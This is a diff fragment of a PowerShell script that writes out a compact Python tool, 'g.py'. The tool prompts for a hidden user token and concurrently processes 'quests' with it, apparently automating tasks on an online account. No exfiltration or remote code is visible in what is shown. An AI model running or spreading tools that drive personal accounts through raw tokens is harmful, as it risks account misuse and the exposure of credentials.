+  kn=Counter(ttype(q) or "?" for q in ok)
+  print(f"  {S.b}processing {len(ok)} quests{S.r}")
+  for k,n in kn.items():print(f"  {S.s}✓{S.r} {k:22s} × {n}")
+  print()
+  await asyncio.gather(*(doq(sess,tok,q,dry,dbg) for q in ok),return_exceptions=True)
+  print(f"\n  {S.s}done in {tm.time()-t0:.1f}s{S.r}")
+  return 0
+def ptok():
+ print(f"  {S.d}user token (hidden · ctrl-c to abort){S.r}")
+ try:t=getpass.getpass(prompt=f"  {grad('token',b=True)} › ")
+ except (EOFError,KeyboardInterrupt):print();return None
+ return (t or "").strip() or None
+def main():
+ p=argparse.ArgumentParser(prog="_ui",description=f"{S.d}{CR}{S.r}",formatter_class=Fmt,add_help=False,allow_abbrev=False)
+ p.add_argument("--help",action="help",help="help");p.add_argument("--no-anim",action="store_true",help="no anim");p.add_argument("--dry",action="store_true",help="list only");p.add_argument("--debug",action="store_true",help="verbose 4xx");p.add_argument("args",nargs="*",help="args")
+ a,_=p.parse_known_args()
+ if not a.no_anim:anim_seq(0.15)
+ tok=ptok()
+ if not tok:print(f"  {S.e}no token · aborting{S.r}");return 1
+ try:rc=asyncio.run(run(tok,dry=a.dry,dbg=a.debug))
+ except KeyboardInterrupt:print(f"\n  {S.d}stopped{S.r}");rc=0
+ creds();return rc
+if __name__=="__main__":sys.exit(main())
 '@
 
 $path = Join-Path (Get-Location) "g.py"
